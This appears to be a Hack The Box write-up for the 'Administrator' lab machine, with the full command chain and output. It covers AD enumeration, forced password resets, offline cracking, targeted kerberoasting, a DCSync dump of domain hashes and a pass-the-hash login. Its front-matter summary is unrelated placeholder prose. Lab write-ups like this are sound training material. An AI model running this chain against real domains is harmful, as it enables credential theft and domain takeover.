@@ -1,0 +1,417 @@
+---
+title: 'Administrator'
+date: '2026-12-01'
+tags: ['windows', 'medium', 'HTB']
+draft: false
+summary: The Time Traveller (for so it will be convenient to speak of him) was
+  expounding a recondite matter to us. His pale grey eyes shone and
+  twinkled, and his usually pale face was flushed and animated...
+---
+
+
+
+Machine info:
+> As is common in real life Windows pentests, you will start the Administrator box with credentials for the following account: Olivia / ichliebedich
+
+We start with a simple nmap scan
+```c
+└─$ nmap -sCV 10.129.1.233
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-08-31 18:46 +0300
+Nmap scan report for 10.129.1.233
+Host is up (0.87s latency).
+Not shown: 987 closed tcp ports (reset)
+PORT     STATE SERVICE       VERSION
+21/tcp   open  ftp           Microsoft ftpd
+| ftp-syst: 
+|_  SYST: Windows_NT
+53/tcp   open  domain        Simple DNS Plus
+88/tcp   open  kerberos-sec  Microsoft Windows Kerberos (server time: 2026-08-31 22:46:16Z)
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+389/tcp  open  ldap          Microsoft Windows Active Directory LDAP (Domain: administrator.htb, Site: Default-First-Site-Name)
+445/tcp  open  microsoft-ds?
+464/tcp  open  kpasswd5?
+593/tcp  open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+636/tcp  open  tcpwrapped
+3268/tcp open  ldap          Microsoft Windows Active Directory LDAP (Domain: administrator.htb, Site: Default-First-Site-Name)
+3269/tcp open  tcpwrapped
+5985/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+Service Info: Host: DC; OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode: 
+|   3.1.1: 
+|_    Message signing enabled and required
+|_clock-skew: 6h59m54s
+| smb2-time: 
+|   date: 2026-08-31T22:47:14
+|_  start_date: N/A
+
+
+```
+
+Since we have credentials, we can check for shares and users 
+```c
+└─$ nxc smb 10.129.1.233 -u Olivia -p ichliebedich --shares --users
+SMB         10.129.1.233    445    DC               [*] Windows Server 2022 Build 20348 x64 (name:DC) (domain:administrator.htb) (signing:True) (SMBv1:None) (Null Auth:True)                                                                                                                     
+SMB         10.129.1.233    445    DC               [+] administrator.htb\Olivia:ichliebedich 
+SMB         10.129.1.233    445    DC               [*] Enumerated shares
+SMB         10.129.1.233    445    DC               Share           Permissions     Remark
+SMB         10.129.1.233    445    DC               -----           -----------     ------
+SMB         10.129.1.233    445    DC               ADMIN$                          Remote Admin
+SMB         10.129.1.233    445    DC               C$                              Default share
+SMB         10.129.1.233    445    DC               IPC$            READ            Remote IPC
+SMB         10.129.1.233    445    DC               NETLOGON        READ            Logon server share 
+SMB         10.129.1.233    445    DC               SYSVOL          READ            Logon server share 
+SMB         10.129.1.233    445    DC               -Username-                    -Last PW Set-       -BadPW- -Description-                                                                                                                                                                       
+SMB         10.129.1.233    445    DC               Administrator                 2024-10-22 18:59:36 0       Built-in account for administering the computer/domain                                                                                                                              
+SMB         10.129.1.233    445    DC               Guest                         <never>             0       Built-in account for guest access to the computer/domain                                                                                                                            
+SMB         10.129.1.233    445    DC               krbtgt                        2024-10-04 19:53:28 0       Key Distribution Center Service Account                                                                                                                                             
+SMB         10.129.1.233    445    DC               olivia                        2024-10-06 01:22:48 0        
+SMB         10.129.1.233    445    DC               michael                       2024-10-06 01:33:37 0        
+SMB         10.129.1.233    445    DC               benjamin                      2024-10-06 01:34:56 0        
+SMB         10.129.1.233    445    DC               emily                         2024-10-30 23:40:02 0        
+SMB         10.129.1.233    445    DC               ethan                         2024-10-12 20:52:14 0        
+SMB         10.129.1.233    445    DC               alexander                     2024-10-31 00:18:04 0        
+SMB         10.129.1.233    445    DC               emma                          2024-10-31 00:18:35 0        
+SMB         10.129.1.233    445    DC               [*] Enumerated 10 local users: ADMINISTRATOR
+
+```
+
+We don't have any non-default shares.
+We can check for kerberostable users
+```c
+└─$ nxc smb 10.129.1.233 -u Olivia -p ichliebedich -k                                                                                            
+SMB         10.129.1.233    445    DC               [*] Windows Server 2022 Build 20348 x64 (name:DC) (domain:administrator.htb) (signing:True) (SMBv1:None) (Null Auth:True)                                                                                                                     
+SMB         10.129.1.233    445    DC               [+] administrator.htb\Olivia:ichliebedich 
+```
+There seems to be none, we can check for ftp, winrm and ldap
+
+```c
+# for ftp
+└─$ nxc ftp smb 10.129.1.233 -u Olivia -p ichliebedich
+FTP         10.129.1.233    21     10.129.1.233     [-] Olivia:ichliebedich (Response:530 User cannot log in, home directory inaccessible.)
+Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
+#for ldap
+└─$ nxc ldap smb 10.129.1.233 -u Olivia -p ichliebedich
+LDAP        10.129.1.233    389    DC               [*] Windows Server 2022 Build 20348 (name:DC) (domain:administrator.htb) (signing:None) (channel binding:No TLS cert)                                                                                                                         
+LDAP        10.129.1.233    389    DC               [+] administrator.htb\Olivia:ichliebedich 
+Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
+#for winrm
+└─$ nxc winrm smb 10.129.1.233 -u Olivia -p ichliebedich                                                                                         
+WINRM       10.129.1.233    5985   DC               [*] Windows Server 2022 Build 20348 (name:DC) (domain:administrator.htb) 
+WINRM       10.129.1.233    5985   DC               [+] administrator.htb\Olivia:ichliebedich (Pwn3d!)
+Running nxc against 2 targets ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━ 100% 0:00:00
+
+
+```
+
+We can now ingest dat to bloodhound to analyze it
+First we have to dump bloodhound data using rusthound:
+```c
+└─$ rusthound-ce -u Olivia -p ichliebedich -d administrator.htb --zip
+---------------------------------------------------
+Initializing RustHound-CE at 02:29:06 on 09/01/26
+Powered by @g0h4n_0
+---------------------------------------------------
+
+[2026-08-31T23:29:06Z INFO  rusthound_ce] Verbosity level: Info
+[2026-08-31T23:29:06Z INFO  rusthound_ce] Collection method: All
+[2026-08-31T23:29:07Z INFO  rusthound_ce::ldap] Connected to ADMINISTRATOR.HTB Active Directory!
+[2026-08-31T23:29:07Z INFO  rusthound_ce::ldap] Starting data collection...
+[2026-08-31T23:29:09Z INFO  rusthound_ce::ldap] Ldap filter : (objectClass=*)
+[2026-08-31T23:29:17Z INFO  rusthound_ce::ldap] All data collected for NamingContext CN=Schema,CN=Configuration,DC=administrator,DC=htb
+[2026-08-31T23:29:17Z INFO  rusthound_ce::ldap] Ldap filter : (objectClass=*)
+[2026-08-31T23:29:18Z INFO  rusthound_ce::ldap] All data collected for NamingContext DC=administrator,DC=htb
+[2026-08-31T23:29:18Z INFO  rusthound_ce::ldap] Ldap filter : (objectClass=*)
+[2026-08-31T23:29:20Z INFO  rusthound_ce::ldap] All data collected for NamingContext DC=DomainDnsZones,DC=administrator,DC=htb
+[2026-08-31T23:29:20Z INFO  rusthound_ce::ldap] Ldap filter : (objectClass=*)
+[2026-08-31T23:29:21Z INFO  rusthound_ce::ldap] All data collected for NamingContext DC=ForestDnsZones,DC=administrator,DC=htb
+[2026-08-31T23:29:21Z INFO  rusthound_ce::ldap] Ldap filter : (objectClass=*)
+[2026-08-31T23:29:33Z INFO  rusthound_ce::ldap] All data collected for NamingContext CN=Configuration,DC=administrator,DC=htb
+[2026-08-31T23:29:33Z INFO  rusthound_ce::api] Starting the LDAP objects parsing...
+⢀ Parsing LDAP objects: 9%                                                                                                                       [2026-08-31T23:29:33Z INFO  rusthound_ce::objects::domain] MachineAccountQuota: 10                                                               
+[2026-08-31T23:29:33Z INFO  rusthound_ce::api] Parsing LDAP objects finished!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::checker] Starting checker to replace some values...
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::checker] Checking and replacing some values finished!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::modules::sessions] [sessions] 0 active target(s) after expiry/enabled filter
+[2026-08-31T23:29:33Z INFO  rusthound_ce::modules::sessions] [sessions] 0 session(s) enumerated in total across 0 host(s)
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] 11 users parsed!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] 61 groups parsed!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] 1 computers parsed!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] 1 ous parsed!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] 1 domains parsed!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] 2 gpos parsed!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] 73 containers parsed!
+[2026-08-31T23:29:33Z INFO  rusthound_ce::json::maker::common] .//20260901022933_administrator-htb_rusthound-ce.zip created!
+
+RustHound-CE Enumeration Completed at 02:29:33 on 09/01/26! Happy Graphing!
+
+```
+
+Now we can ingest it to blodhound and see what we can find
+
+![](Pasted%20image%2020260901023716.png)
+
+We can see olivia has `GenericAll` permissions on michael
+
+> [!NOTE]
+> In BloodHound, **"GenericAll"** means a user or group has **full control** over another object in Active Directory. It's the digital equivalent of having a master key: the owner can do almost anything they want with that object.
+
+Also Michael has a `ForceChangePassword` on Benjamin
+ ![](Pasted%20image%2020260901024309.png)
+
+Benjamin also is a member of `share moderators`
+![](Pasted%20image%2020260901024652.png)
+
+> [!NOTE]
+> SHARE MODERATOR role manages the "shared content" within the BloodHound application, essentially controlling what analysis results are visible to other users in a collaborative environment
+
+Now we change Michael's password , change benjamins credentials  using michael's
+
+Changing Michael's password
+```c
+└─$ bloodyad --host dc.administrator.htb -u Olivia -p ichliebedich set password michael football1
+[+] Password changed successfully!
+```
+
+To confirm if they working 
+```c
+└─$ nxc smb 10.129.1.233 -u michael -p football1
+SMB         10.129.1.233    445    DC               [*] Windows Server 2022 Build 20348 x64 (name:DC) (domain:administrator.htb) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.129.1.233    445    DC               [+] administrator.htb\michael:football1 
+
+```
+
+Changing Benjamin's password:
+```c
+└─$ bloodyad --host dc.administrator.htb -u michael -p football1 set password benjamin football2
+[+] Password changed successfully!
+```
+
+Turns out benjamin has access to ftp
+```c
+└─$ nxc ftp 10.129.1.233 -u benjamin -p football2
+FTP         10.129.1.233    21     10.129.1.233     [+] benjamin:football2
+```
+ 
+Now we can log in as benjamin
+```c
+└─$ ftp 10.129.1.233
+Connected to 10.129.1.233.
+220 Microsoft FTP Service
+Name (10.129.1.233:octi): benjamin
+331 Password required
+Password: 
+230 User logged in.
+Remote system type is Windows_NT.
+ftp> pwd
+Remote directory: /
+ftp> ls
+229 Entering Extended Passive Mode (|||53918|)
+125 Data connection already open; Transfer starting.
+10-05-24  09:13AM                  952 Backup.psafe3
+226 Transfer complete.
+ftp> get Backup.psafe3
+local: Backup.psafe3 remote: Backup.psafe3
+229 Entering Extended Passive Mode (|||53922|)
+125 Data connection already open; Transfer starting.
+100% |****************************************************************************************************|   952        1.29 KiB/s    00:00 ETA
+226 Transfer complete.
+WARNING! 3 bare linefeeds received in ASCII mode.
+File may not have transferred correctly.
+952 bytes received in 00:01 (0.90 KiB/s)
+ftp> 
+```
+ 
+On opening the file we get it is password protected
+![](Pasted%20image%2020260901041213.png)
+Having the file we can convert it to hash and crack the password
+```c
+└─$ pwsafe2john Backup.psafe3 > Backup.hash                     
+
+└─$ john -w=/usr/share/wordlists/rockyou.txt Backup.hash 
+Using default input encoding: UTF-8
+Loaded 1 password hash (pwsafe, Password Safe [SHA256 256/256 AVX2 8x])
+Cost 1 (iteration count) is 2048 for all loaded hashes
+Will run 8 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+tekieromucho     (Backu)     
+1g 0:00:00:00 DONE (2026-09-01 03:33) 2.631g/s 21557p/s 21557c/s 21557C/s 123456..whitetiger
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed. 
+
+```
+
+And we get password `tekieromucho` , we open it
+![](Pasted%20image%2020260901041408.png)
+
+We save the users and passwors in separate files
+```c
+└─$ nxc smb DC.administrator.htb -u psafe.users -p psafe.pass  --no-brute --continue-on-success
+SMB         10.129.1.233    445    DC               [*] Windows Server 2022 Build 20348 x64 (name:DC) (domain:administrator.htb) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.129.1.233    445    DC               [-] administrator.htb\alexander:UrkIbagoxMyUGw0aPlj9B0AXSea4Sw STATUS_LOGON_FAILURE 
+SMB         10.129.1.233    445    DC               [+] administrator.htb\emily:UXLCI5iETUsIBoFVTj8yQFKoHjXmb 
+SMB         10.129.1.233    445    DC               [-] administrator.htb\emma:WwANQWnmJnGV07WQN8bMS7FMAbjNur STATUS_LOGON_FAILURE
+```
+
+`emily:UXLCI5iETUsIBoFVTj8yQFKoHjXmb` these creds work
+We can also winrm
+```c
+└─$ evil-winrm -i dc.administrator.htb -u emily -p UXLCI5iETUsIBoFVTj8yQFKoHjXmb
+                                        
+Evil-WinRM shell v3.9
+                                        
+Warning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline
+                                        
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+                                        
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\emily\Documents> pwd
+
+Path
+----
+C:\Users\emily\Documents
+
+
+*Evil-WinRM* PS C:\Users\emily\Documents> ls
+*Evil-WinRM* PS C:\Users\emily\Documents> cd ../desktop
+*Evil-WinRM* PS C:\Users\emily\desktop> ls
+
+
+    Directory: C:\Users\emily\desktop
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----        10/30/2024   2:23 PM           2308 Microsoft Edge.lnk
+-ar---          9/1/2026   7:19 AM             34 user.txt
+
+
+```
+Also we can see Emily has `genericwrite`  on Ethan
+![](Pasted%20image%2020260901045152.png)
+
+It is essential for add spn in target kerberoasting, this is because before spn the account is a normal user and after adding spn, account is a service user 
+
+
+
+> [!NOTE] *important caveat*
+> Adding an SPN requires **Write permissions** on the target account or **GenericAll**, which is already a significant privilege.
+
+To add spn we have to do a target kerberoasting 
+```c
+└─$ targetedKerberoast.py -v -d 'administrator.htb' -u emily -p 'UXLCI5iETUsIBoFVTj8yQFKoHjXmb' --dc-host DC.administrator.htb
+[*] Starting kerberoast attacks
+[*] Fetching usernames from Active Directory with LDAP
+[VERBOSE] SPN added successfully for (ethan)
+[+] Printing hash for (ethan)
+$krb5tgs$23$*ethan$ADMINISTRATOR.HTB$administrator.htb/ethan*$ddd44f917dc07f840da3e3ecfd545a8f$856dea9fbf515cf2b5f9217cd8a2595a56b4b16d01f96a7f88e73bad1f600bd817edc12bc07361f3a98ada9594467833b3b8d5d4f7dddc3b5da2cc6078b0bb37bbf6df8ebf70a431460e31cc2a5833b0dad80cce7494a8097b0ab922a4479d4c88f3a6d8e8c09130d2535453b54dec7fc898c4cb10bf74789d9e7c134d63147d2ae15c53a8ee7e844bd17d46ab83d7c7bae605aa8cdba43cdebd4fe2e6ec335c0b76072b1d4f5d52d8aa0980a686454b6268fc5950bf43037ae8c68b6c1c5101035a44a8ce2473d16608301c45c05b988b19826bf868eb2901c168648d3fa21e7d772a5035ea1ec10e57351bc70fa1ba45cccc67ec46211792959e5a465f1b3e511b7524b591b81a28743a2cf739c22a1a22a427d27fc500dcdff361dce1235a02b466164f2ae046d56b22a23978ee35af6380e2a9ea6200cb15c4bd43e45334a811298e4603757364023642338d9feaecd2e733c8ea8127f4973a450fcb7064972ee4a8bec6ed0281b29b3fa218ee190014ce408873718971783b0393f8f9d425427257a6d783d11b84f9d592381d5f493208c81eb6b8ffe61110e1592a88f4fd16f8246e1825dc51a9f06e23cf7ce362e308577071aab2b454b9e770330a11ddd63cfe658b37e2b299f047ef147ba43a88df6b4d2e03cd3e913d628b54aecf8b532367f40486ffecd9abfa6900d0f69ad58fee57070fb6713ab73717e1895cdf557b46d33009ee261b6317b7cd883dfd10ed56f9f6201b356fc1385dd8ad63bbe0a06e4cf3570013f29def2afdb6f4250258646b349fd67a3fd9de5d860f22fc3767c404694b5290cd7c6172a2c2bd83709ee13244ef9c5577a2608e6e8ade5a6d1f90a1d7bbbc4a9c039279f01016df221d9959e7d14fbe3c524db40960cf4e579fb4f0c7135693dd400541dc0a61e250e16132de348d31e4a4f9d884b5323ca26e376033cb717560c8d289c6f9eeff8dfd6bdcda4f0097c18e3e3d293c41ae66a3c400b1ed9f9eb7688ab4166292a683646d5bbb443df533c1485b22f46d2d95223f201887170b41e5e3668ee1340c11b80024d88c2e8e85fe403e15e26eaee3e1b645e68c7e72e4f8642de915b0cc62603cdb8528750aaa7bf4452b522c50394519a54f0a7ce37f2c493c5e7bd87716bffc6ad64e425fd0c17d58df14d7665a789a550f0850f7340762220018019b34cb495c03d0bb316bc99283e06fd0c8900b6b7968b59e7fe3750ef029f56f8f7f87545cb49adabcb8f084b6d2c38ff9a36af002008fa1c816291e76c3947b5610687f95bd01695b2b8c049ec83e84cee293e82226388f3ddc7da94e6e464208bd27f366cae4e7ebd4412446fe1199f8982ce58e46402f755f2bb862b5645027406f456f8dcde62770733e38c56671ad67aea8045016b9eab2eadec6123f660ff30dc454acedaad37ab55715bf866943b39b42fc909c3a1acd4b949af60e6e74a98d03a005fbb493d35aa8c230570680ce57ab1908692855c541530f19426627be817e402904942814782670a1b2
+[VERBOSE] SPN removed successfully for (ethan)
+```
+
+We have a hash for ethan generated
+We save it and crack it using john
+```c
+└─$ john -w=/usr/share/wordlists/rockyou.txt ethan.hash 
+Using default input encoding: UTF-8
+Loaded 1 password hash (krb5tgs, Kerberos 5 TGS etype 23 [MD4 HMAC-MD5 RC4])
+Will run 8 OpenMP threads
+Press 'q' or Ctrl-C to abort, almost any other key for status
+limpbizkit       (?)     
+1g 0:00:00:00 DONE (2026-09-01 19:37) 50.00g/s 307200p/s 307200c/s 307200C/s newzealand..iheartyou
+Use the "--show" option to display all of the cracked passwords reliably
+Session completed. 
+```
+
+We have the password as `limpbizkit` we can dcsync
+
+```c
+└─$ impacket-secretsdump administator.htb/ethan:limpbizkit@dc.administrator.htb
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[-] RemoteOperations failed: DCERPC Runtime Error: code: 0x5 - rpc_s_access_denied 
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:3dc553ce4b9fd20bd016e098d2d2fd2e:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:1181ba47d45fa2c76385a82409cbfaf6:::
+administrator.htb\olivia:1108:aad3b435b51404eeaad3b435b51404ee:fbaa3e2294376dc0f5aeb6b41ffa52b7:::
+administrator.htb\michael:1109:aad3b435b51404eeaad3b435b51404ee:8864a202387fccd97844b924072e1467:::
+administrator.htb\benjamin:1110:aad3b435b51404eeaad3b435b51404ee:95687598bfb05cd32eaa2831e0ae6850:::
+administrator.htb\emily:1112:aad3b435b51404eeaad3b435b51404ee:eb200a2583a88ace2983ee5caa520f31:::
+administrator.htb\ethan:1113:aad3b435b51404eeaad3b435b51404ee:5c2b9f97e0620c3d307de85a93179884:::
+administrator.htb\alexander:3601:aad3b435b51404eeaad3b435b51404ee:cdc9e5f3b0631aa3600e0bfec00a0199:::
+administrator.htb\emma:3602:aad3b435b51404eeaad3b435b51404ee:11ecd72c969a57c34c819b41b54455c9:::
+DC$:1000:aad3b435b51404eeaad3b435b51404ee:cf411ddad4807b5b4a275d31caa1d4b3:::
+[*] Kerberos keys grabbed
+Administrator:aes256-cts-hmac-sha1-96:9d453509ca9b7bec02ea8c2161d2d340fd94bf30cc7e52cb94853a04e9e69664
+Administrator:aes128-cts-hmac-sha1-96:08b0633a8dd5f1d6cbea29014caea5a2
+Administrator:des-cbc-md5:403286f7cdf18385
+krbtgt:aes256-cts-hmac-sha1-96:920ce354811a517c703a217ddca0175411d4a3c0880c359b2fdc1a494fb13648
+krbtgt:aes128-cts-hmac-sha1-96:aadb89e07c87bcaf9c540940fab4af94
+krbtgt:des-cbc-md5:2c0bc7d0250dbfc7
+administrator.htb\olivia:aes256-cts-hmac-sha1-96:713f215fa5cc408ee5ba000e178f9d8ac220d68d294b077cb03aecc5f4c4e4f3
+administrator.htb\olivia:aes128-cts-hmac-sha1-96:3d15ec169119d785a0ca2997f5d2aa48
+administrator.htb\olivia:des-cbc-md5:bc2a4a7929c198e9
+administrator.htb\michael:aes256-cts-hmac-sha1-96:b360c36cb6777b8cc3d88ab1aa60f0064e6ea4fc9b9a4ebacf66345118c0e959
+administrator.htb\michael:aes128-cts-hmac-sha1-96:bc3c8269d1a4a82dc55563519f16de8b
+administrator.htb\michael:des-cbc-md5:43c2bc231598012a
+administrator.htb\benjamin:aes256-cts-hmac-sha1-96:a0bbafbc6a28ed32269e6a2cc2a0ccb35ac3d7314633815768f0518ebae6847f
+administrator.htb\benjamin:aes128-cts-hmac-sha1-96:426ca56d39fe628d47066fc3448b645e
+administrator.htb\benjamin:des-cbc-md5:b6f84a864376a4ad
+administrator.htb\emily:aes256-cts-hmac-sha1-96:53063129cd0e59d79b83025fbb4cf89b975a961f996c26cdedc8c6991e92b7c4
+administrator.htb\emily:aes128-cts-hmac-sha1-96:fb2a594e5ff3a289fac7a27bbb328218
+administrator.htb\emily:des-cbc-md5:804343fb6e0dbc51
+administrator.htb\ethan:aes256-cts-hmac-sha1-96:e8577755add681a799a8f9fbcddecc4c3a3296329512bdae2454b6641bd3270f
+administrator.htb\ethan:aes128-cts-hmac-sha1-96:e67d5744a884d8b137040d9ec3c6b49f
+administrator.htb\ethan:des-cbc-md5:58387aef9d6754fb
+administrator.htb\alexander:aes256-cts-hmac-sha1-96:b78d0aa466f36903311913f9caa7ef9cff55a2d9f450325b2fb390fbebdb50b6
+administrator.htb\alexander:aes128-cts-hmac-sha1-96:ac291386e48626f32ecfb87871cdeade
+administrator.htb\alexander:des-cbc-md5:49ba9dcb6d07d0bf
+administrator.htb\emma:aes256-cts-hmac-sha1-96:951a211a757b8ea8f566e5f3a7b42122727d014cb13777c7784a7d605a89ff82
+administrator.htb\emma:aes128-cts-hmac-sha1-96:aa24ed627234fb9c520240ceef84cd5e
+administrator.htb\emma:des-cbc-md5:3249fba89813ef5d
+DC$:aes256-cts-hmac-sha1-96:98ef91c128122134296e67e713b233697cd313ae864b1f26ac1b8bc4ec1b4ccb
+DC$:aes128-cts-hmac-sha1-96:7068a4761df2f6c760ad9018c8bd206d
+DC$:des-cbc-md5:f483547c4325492a
+[*] Cleaning up...
+```
+
+
+> [!NOTE] important caveat
+> The term "DC sync" (specifically the **DCSync** attack) is used in cybersecurity to describe a technique that allows an attacker to steal domain credentials from Active Directory. It achieves this not by attacking a domain controller directly, but by impersonating one to request a copy of the password data
+
+We get an administrator hash so we can evil-winrm 
+```c
+└─$ evil-winrm -i dc.administrator.htb -u administrator -H 3dc553ce4b9fd20bd016e098d2d2fd2e
+                                        
+Evil-WinRM shell v3.9
+                                        
+Warning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline
+                                        
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+                                        
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\Administrator\Documents> pwd
+
+Path
+----
+C:\Users\Administrator\Documents
+
+
+*Evil-WinRM* PS C:\Users\Administrator\Documents> cd ../desktop
+*Evil-WinRM* PS C:\Users\Administrator\desktop> ls
+
+
+    Directory: C:\Users\Administrator\desktop
+
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-ar---          9/1/2026   7:19 AM             34 root.txt
+
+```
+
